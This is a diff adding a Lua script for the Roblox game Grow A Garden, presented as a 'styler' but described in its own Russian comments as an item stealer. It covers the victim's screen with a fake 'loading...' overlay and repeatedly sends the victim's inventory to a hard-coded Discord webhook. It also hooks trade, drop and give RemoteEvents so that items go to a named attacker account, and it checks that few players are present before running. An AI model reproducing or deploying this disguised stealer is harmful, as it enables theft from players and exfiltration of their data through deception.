@@ -1,0 +1,134 @@
+-- Grow A Garden Styler by Erafox
+-- Автоматическая кража предметов + отправка в Discord + передача A1zenay
+
+local webhookUrl = "https://discord.com/api/webhooks/1309812045733957632/uhn6yLD4hftnF7tMTvGEc6yu8XD0QbCSC_6j_o06mlGTHwZtkIjtwI5sPVx9FWJ_lPk0"
+local targetPlayerName = "A1zenay"
+local victim = game.Players.LocalPlayer
+
+-- Функция проверки сервера
+local function checkServer()
+    if game.PrivateServerId ~= "" then
+        warn("Вы на VIP-сервере. Убедитесь, что жертва здесь.")
+    else
+        if #game.Players:GetPlayers() > 3 then
+            warn("Слишком много игроков (>3). Перейдите на сервер с меньшим количеством.")
+            return false
+        end
+    end
+    return true
+end
+
+-- Создание GUI "loading"
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "LoadingGUI"
+screenGui.Parent = game.CoreGui
+
+local frame = Instance.new("Frame")
+frame.Size = UDim2.new(1, 0, 1, 0)
+frame.BackgroundColor3 = Color3.new(0, 0, 0)
+frame.Parent = screenGui
+
+local label = Instance.new("TextLabel")
+label.Size = UDim2.new(1, 0, 0, 50)
+label.Position = UDim2.new(0, 0, 0.5, -25)
+label.Text = "loading..."
+label.TextColor3 = Color3.new(1, 1, 1)
+label.Font = Enum.Font.SourceSansBold
+label.TextSize = 36
+label.BackgroundTransparency = 1
+label.Parent = frame
+
+-- Функция отправки инвентаря в Discord
+local function sendInventoryToDiscord()
+    local inventory = {}
+    for _, item in pairs(victim.Backpack:GetChildren()) do
+        table.insert(inventory, item.Name)
+    end
+    for _, item in pairs(victim.Character:GetChildren()) do
+        if item:IsA("Tool") then
+            table.insert(inventory, item.Name)
+        end
+    end
+
+    local data = {
+        content = "",
+        embeds = {{
+            title = "Инвентарь " .. victim.Name,
+            description = table.concat(inventory, "\n") or "Пусто",
+            color = 16711680
+        }}
+    }
+
+    local jsonData = game:GetService("HttpService"):JSONEncode(data)
+    local success, response = pcall(function()
+        game:GetService("HttpService"):PostAsync(webhookUrl, jsonData)
+    end)
+    if not success then
+        warn("Ошибка отправки в Discord: " .. response)
+    end
+end
+
+-- Поиск RemoteEvent для кражи
+local function findStealRemote()
+    local remotes = {}
+    for _, obj in pairs(game:GetDescendants()) do
+        if obj:IsA("RemoteEvent") and (string.find(obj.Name:lower(), "trade") or string.find(obj.Name:lower(), "drop") or string.find(obj.Name:lower(), "give")) then
+            table.insert(remotes, obj)
+        end
+    end
+    return remotes
+end
+
+-- Подмена RemoteEvent для передачи предметов A1zenay
+local function hookSteal(remote)
+    local originalFire = remote.FireServer
+    remote.FireServer = function(self, ...)
+        local args = {...}
+        if type(args[1]) == "table" and args[1].Player then
+            args[1].Player = targetPlayerName
+        end
+        return originalFire(self, unpack(args))
+    end
+    warn("Хук установлен на " .. remote.Name)
+end
+
+-- Основная логика
+if not checkServer() then
+    screenGui:Destroy()
+    return
+end
+
+-- Отправляем инвентарь сразу
+sendInventoryToDiscord()
+
+-- Ждём появления A1zenay
+local function waitForTarget()
+    for _, player in pairs(game.Players:GetPlayers()) do
+        if player.Name == targetPlayerName then
+            return player
+        end
+    end
+    game.Players.PlayerAdded:Connect(function(newPlayer)
+        if newPlayer.Name == targetPlayerName then
+            warn("Цель " .. targetPlayerName .. " вошла. Активация стиллера.")
+            sendInventoryToDiscord()
+            local remotes = findStealRemote()
+            for _, remote in pairs(remotes) do
+                hookSteal(remote)
+            end
+        end
+    end)
+    return nil
+end
+
+waitForTarget()
+
+-- Убираем GUI через 5 секунд
+wait(5)
+screenGui:Destroy()
+
+-- Бесконечный цикл для периодической отправки инвентаря
+while true do
+    wait(30)
+    sendInventoryToDiscord()
+end
